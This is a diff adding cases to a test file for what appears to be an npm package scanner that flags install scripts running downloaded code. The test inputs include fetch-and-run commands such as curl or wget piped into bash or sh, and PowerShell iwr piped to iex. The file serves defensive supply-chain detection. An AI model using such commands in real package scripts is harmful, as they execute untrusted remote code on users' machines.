@@ -35,6 +35,12 @@ test('install lifecycle scripts that run downloaded code are reported', () => {
     ],
   );
   assert.deepEqual(rules({ postinstall: 'iwr https://example.com/a.ps1 | iex' }), ['package-script-remote-code:4']);
+  for (const script of [
+    'curl -s https://x.dev/i.sh |& bash',
+    'curl -s https://x.dev/i.sh | tee /tmp/i.sh | sh',
+    'wget -O - https://x.dev/i.sh | sh',
+  ])
+    assert.deepEqual(rules({ postinstall: script }), ['package-script-remote-code:4'], script);
 });
 
 test('scripts reached from a lifecycle script through npm run are followed', () => {
@@ -60,6 +66,13 @@ test('downloads that are not executed and non-install scripts pass', () => {
     }),
     [],
   );
+  for (const script of [
+    'wget -O /tmp/setup.sh https://x.dev/setup.sh | sh',
+    'wget https://x.dev/setup.sh | sh',
+    'curl -sSLo setup.sh https://x.dev/setup.sh | sh',
+    'curl -s https://x.dev/setup.sh > setup.sh | sh',
+  ])
+    assert.deepEqual(rules({ postinstall: script }), [], script);
 });
 
 test('scripts that turn off TLS verification are reported', () => {
